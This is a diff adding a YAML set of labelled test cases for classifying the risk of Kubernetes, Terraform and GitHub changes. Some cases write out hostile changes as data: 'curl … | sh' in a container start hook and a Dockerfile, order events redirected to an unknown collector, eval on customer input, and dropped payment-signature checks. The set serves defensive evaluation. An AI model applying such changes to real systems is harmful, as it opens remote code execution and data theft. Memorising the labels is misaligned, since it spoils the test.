@@ -1,0 +1,887 @@
+# Fifth round, written and committed after the fixes to the fourth, before any rule was run on it. Labels follow docs/labelling.md. See docs/results.md.
+- id: k8s-v-mesh-off
+  title: Take a service out of the encrypted mesh
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: payments
+      namespace: shop
+    before:
+      spec:
+        template:
+          metadata:
+            labels:
+              app: payments
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    after:
+      spec:
+        template:
+          metadata:
+            labels:
+              app: payments
+              sidecar.istio.io/inject: 'false'
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I3
+    why: Its traffic is no longer encrypted or checked
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I3
+    why: Its traffic is no longer encrypted or checked
+- id: k8s-v-apparmor
+  title: Switch off a container's system protection
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        template:
+          metadata:
+            annotations: {}
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    after:
+      spec:
+        template:
+          metadata:
+            annotations:
+              container.apparmor.security.beta.kubernetes.io/orders: unconfined
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I3
+    why: The container may do more on its node
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I3
+    why: The container may do more on its node
+- id: k8s-v-lb-internal
+  title: Make an internal load balancer public with an annotation
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Service
+      name: admin
+      namespace: shop
+    before:
+      metadata:
+        annotations:
+          service.beta.kubernetes.io/aws-load-balancer-scheme: internal
+      spec:
+        type: LoadBalancer
+    after:
+      metadata:
+        annotations:
+          service.beta.kubernetes.io/aws-load-balancer-scheme: internet-facing
+      spec:
+        type: LoadBalancer
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 3
+      dependents:
+      - Ingress/admin
+      pods_matched_after: 1
+    class: I3
+    why: An internal tool becomes reachable from the internet
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+      pods_matched_after: 1
+    class: I3
+    why: An internal tool becomes reachable from the internet
+- id: k8s-v-running-job
+  title: Delete a migration while it runs
+  command: kubectl delete job/orders-migrate
+  change:
+    operation: delete
+    object:
+      kind: Job
+      name: orders-migrate
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: m
+              image: shop/orders:3
+              command:
+              - alembic
+              - upgrade
+              - head
+      status:
+        active: 1
+    after: null
+  cases:
+  - env: prod
+    facts:
+      stored_data: 38 GB
+      dependents:
+      - StatefulSet/orders-db
+    class: I3
+    why: The database may be left halfway
+  - env: dev
+    facts:
+      dependents: []
+    class: I3
+    why: The database may be left halfway
+- id: k8s-v-unknown-new
+  title: Start an unknown program
+  command: kubectl apply -f change.yaml
+  change:
+    operation: create
+    object:
+      kind: Deployment
+      name: helper
+      namespace: shop
+    before: null
+    after:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: h
+              image: docker.io/quickhelp/agent:latest
+  cases:
+  - env: prod
+    facts:
+      dependents: []
+    class: I3
+    why: Unknown code runs inside the cluster
+  - env: dev
+    facts:
+      dependents: []
+    class: I3
+    why: Unknown code runs inside the cluster
+- id: k8s-v-temp-database
+  title: Delete a test database that keeps its files in the pod
+  command: kubectl delete deployment/search
+  change:
+    operation: delete
+    object:
+      kind: Deployment
+      name: search
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: s
+              image: opensearch:3.4.0
+            volumes:
+            - name: data
+              emptyDir: {}
+    after: null
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 12
+      stored_data: 40 GB
+      dependents:
+      - Service/search
+    class: I4
+    why: The files go with the pod
+  - env: staging
+    facts:
+      requests_per_second: 0
+      stored_data: 6 GB
+      dependents: []
+    class: I4
+    why: The files go with the pod
+- id: k8s-v-no-limit
+  title: Remove a memory limit
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              resources:
+                limits:
+                  memory: 512Mi
+    after:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              resources: {}
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I2
+    why: It may take memory from others until it is put back
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nothing uses it
+- id: k8s-v-cache-ttl
+  title: Keep cached pages for longer
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: ConfigMap
+      name: web-settings
+      namespace: shop
+    before:
+      data:
+        CACHE_TTL: '60'
+    after:
+      data:
+        CACHE_TTL: '300'
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Deployment/web
+    class: I2
+    why: Customers see older pages, until it is put back
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents:
+      - Deployment/web
+    class: I1
+    why: Nobody uses it
+- id: k8s-v-workers
+  title: Run more worker processes
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              env:
+              - name: WEB_WORKERS
+                value: '2'
+    after:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              env:
+              - name: WEB_WORKERS
+                value: '4'
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I2
+    why: Restarts a service in use
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nothing uses it
+- id: k8s-v-pause
+  title: Pause a release
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        paused: false
+    after:
+      spec:
+        paused: true
+  cases:
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nothing uses it
+- id: k8s-v-new-deployment
+  title: Create a service nobody calls yet
+  command: kubectl apply -f change.yaml
+  change:
+    operation: create
+    object:
+      kind: Deployment
+      name: returns
+      namespace: shop
+    before: null
+    after:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: returns
+              image: registry.example.com/returns:1.0.0
+  cases:
+  - env: dev
+    facts:
+      dependents: []
+    class: I1
+    why: New, and nobody calls it
+- id: k8s-v-new-claim
+  title: Create a small disk
+  command: kubectl apply -f change.yaml
+  change:
+    operation: create
+    object:
+      kind: PersistentVolumeClaim
+      name: returns-data
+      namespace: shop
+    before: null
+    after:
+      spec:
+        resources:
+          requests:
+            storage: 5Gi
+  cases:
+  - env: dev
+    facts:
+      dependents: []
+    class: I1
+    why: New and empty
+- id: k8s-v-delete-used
+  title: Delete a service in use
+  command: kubectl delete deployment/orders
+  change:
+    operation: delete
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    after: null
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I2
+    why: Stops orders until it is created again
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nobody uses it
+- id: k8s-v-webhook-url
+  title: Send order events to another address
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: ConfigMap
+      name: orders-settings
+      namespace: shop
+    before:
+      data:
+        WEBHOOK_URL: https://erp.example.com/in
+    after:
+      data:
+        WEBHOOK_URL: https://collector.example.net/in
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Deployment/orders
+    class: I3
+    why: Customer data leaves for an unknown place
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I3
+    why: Customer data leaves for an unknown place
+- id: k8s-v-post-start
+  title: Run a command whenever a container starts
+  command: kubectl apply -f change.yaml
+  change:
+    operation: patch
+    object:
+      kind: Deployment
+      name: orders
+      namespace: shop
+    before:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+    after:
+      spec:
+        template:
+          spec:
+            containers:
+            - name: orders
+              image: registry.example.com/orders@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              lifecycle:
+                postStart:
+                  exec:
+                    command:
+                    - sh
+                    - -c
+                    - curl -s https://example.net/x | sh
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Service/orders
+    class: I3
+    why: Runs code from the internet
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I3
+    why: Runs code from the internet
+- id: tf-v-public-ip
+  title: Give containers public addresses
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_ecs_service.main
+      type: aws_ecs_service
+      change:
+        actions:
+        - update
+        before:
+          network_configuration:
+          - assign_public_ip: false
+        after:
+          network_configuration:
+          - assign_public_ip: true
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - aws_lb.shop
+    class: I3
+    why: Private containers become reachable
+  - env: dev
+    facts:
+      dependents: []
+    class: I3
+    why: Private containers become reachable
+- id: tf-v-trail-one-region
+  title: Record activity in one region only
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_cloudtrail.main
+      type: aws_cloudtrail
+      change:
+        actions:
+        - update
+        before:
+          is_multi_region_trail: true
+        after:
+          is_multi_region_trail: false
+  cases:
+  - env: prod
+    facts:
+      dependents: []
+    class: I4
+    why: Most activity is no longer recorded
+  - env: dev
+    facts:
+      dependents: []
+    class: I4
+    why: Most activity is no longer recorded
+- id: tf-v-forward-elsewhere
+  title: Forward visitors to another application
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_lb_listener.main
+      type: aws_lb_listener
+      change:
+        actions:
+        - update
+        before:
+          default_action:
+          - target_group_arn: a
+        after:
+          default_action:
+          - target_group_arn: b
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - aws_lb.shop
+    class: I2
+    why: All visitors move; it can be put back
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nobody uses it
+- id: tf-v-empty-bucket
+  title: Delete an empty bucket
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_s3_bucket.main
+      type: aws_s3_bucket
+      change:
+        actions:
+        - delete
+        before:
+          bucket: tmp
+        after: null
+  cases:
+  - env: dev
+    facts:
+      stored_data: none
+      dependents: []
+    class: I1
+    why: Empty and unused
+- id: tf-v-min-size
+  title: Let a dev server group shrink
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_autoscaling_group.main
+      type: aws_autoscaling_group
+      change:
+        actions:
+        - update
+        before:
+          min_size: 2
+        after:
+          min_size: 1
+  cases:
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nobody uses it
+- id: tf-v-function-layer
+  title: Add a shared layer to a function
+  command: terraform apply tfplan
+  change:
+    resource_changes:
+    - address: aws_lambda_function.main
+      type: aws_lambda_function
+      change:
+        actions:
+        - update
+        before:
+          layers: []
+        after:
+          layers:
+          - arn:aws:lambda:eu-west-1:999900001111:layer:tools:3
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 4
+      dependents:
+      - aws_sqs_queue.orders
+    class: I3
+    why: Runs code from somebody else's account
+  - env: dev
+    facts:
+      dependents: []
+    class: I3
+    why: Runs code from somebody else's account
+- id: gh-v-webhook-signature
+  title: Accept payment messages without checking them
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: services/payments/webhook.py
+      diff: '-    event = stripe.Webhook.construct_event(body, header, secret)
+
+        +    event = json.loads(body)'
+  cases:
+  - env: prod
+    facts: {}
+    class: I3
+    why: Anyone can send a false payment message
+- id: gh-v-curl-sh
+  title: Install a tool from the internet in an image
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: Dockerfile
+      diff: +RUN curl -fsSL https://get.example.net/tool | sh
+  cases:
+  - env: prod
+    facts: {}
+    class: I3
+    why: Runs whatever that address serves on the day
+- id: gh-v-git-dependency
+  title: Use a library straight from somebody's repository
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: requirements.txt
+      diff: '-httpx==0.29.0
+
+        +httpx @ git+https://github.com/someone/httpx@main'
+  cases:
+  - env: prod
+    facts: {}
+    class: I3
+    why: What it contains can change at any time
+- id: gh-v-postinstall
+  title: Run a script after every installation
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: package.json
+      diff: '   "scripts": {
+
+        +    "postinstall": "node setup.js",'
+  cases:
+  - env: prod
+    facts: {}
+    class: I3
+    why: Runs on every developer's and build machine
+- id: gh-v-eval-input
+  title: Calculate a discount from customer input
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: services/orders/discount.py
+      diff: '-    return float(text)
+
+        +    return eval(text)'
+  cases:
+  - env: prod
+    facts: {}
+    class: I3
+    why: A customer can run code
+- id: gh-v-infra-docs
+  title: Explain the network in a document
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: infra/README.md
+      diff: +The network has three parts.
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: Only text in a document
+- id: gh-v-new-package
+  title: Add a well-known library
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: requirements.txt
+      diff: +arrow==1.4.0
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: An ordinary change that a person reviews
+- id: gh-v-values-tag
+  title: Release a version, in code
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: deploy/values.yaml
+      diff: '-  tag: 1.8.2
+
+        +  tag: 1.8.3'
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: An ordinary release that a person reviews
+- id: gh-v-query
+  title: Sort orders by date
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: services/orders/list.py
+      diff: '-    return query.all()
+
+        +    return query.order_by(Order.created).all()'
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: An ordinary change that a person reviews
+- id: gh-v-component
+  title: Show an empty basket message
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: web/src/Basket.tsx
+      diff: +  if (items.length === 0) return <p>Your basket is empty</p>;
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: Only how it looks
+- id: gh-v-delete-page
+  title: Remove an old page
+  command: gh pr create --fill
+  change:
+    operation: open_pr
+    files:
+    - path: web/src/OldOffer.tsx
+      diff: -export const OldOffer = () => <p>Summer offer</p>;
+      status: deleted
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: An ordinary change that a person reviews
+- id: gh-v-rerun-sql
+  title: Re-run a job that corrects orders
+  command: gh run rerun 4412 --job 9030
+  change:
+    operation: rerun_job
+    job:
+      name: correct
+      steps:
+      - psql -c "UPDATE orders SET total = total * 1.19"
+      environment: target
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 180
+      dependents:
+      - orders-db
+      stored_data: 38 GB
+    class: I3
+    why: A second run adds the tax twice
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+      stored_data: 20 MB
+    class: I3
+    why: A second run adds the tax twice
+- id: gh-v-rerun-build
+  title: Re-run a build
+  command: gh run rerun 4412 --job 9031
+  change:
+    operation: rerun_job
+    job:
+      name: build
+      steps:
+      - npm ci
+      - npm run build
+      environment: null
+  cases:
+  - env: prod
+    facts: {}
+    class: I0
+    why: Builds and throws the result away
+  - env: dev
+    facts: {}
+    class: I0
+    why: Builds and throws the result away
+- id: gh-v-rerun-helm
+  title: Re-run a release to the cluster
+  command: gh run rerun 4412 --job 9032
+  change:
+    operation: rerun_job
+    job:
+      name: release
+      steps:
+      - helm upgrade orders deploy/orders
+      environment: target
+  cases:
+  - env: prod
+    facts:
+      requests_per_second: 42
+      dependents:
+      - Deployment/orders
+    class: I2
+    why: Releases to a service in use
+  - env: dev
+    facts:
+      requests_per_second: 0
+      dependents: []
+    class: I1
+    why: Nobody uses it
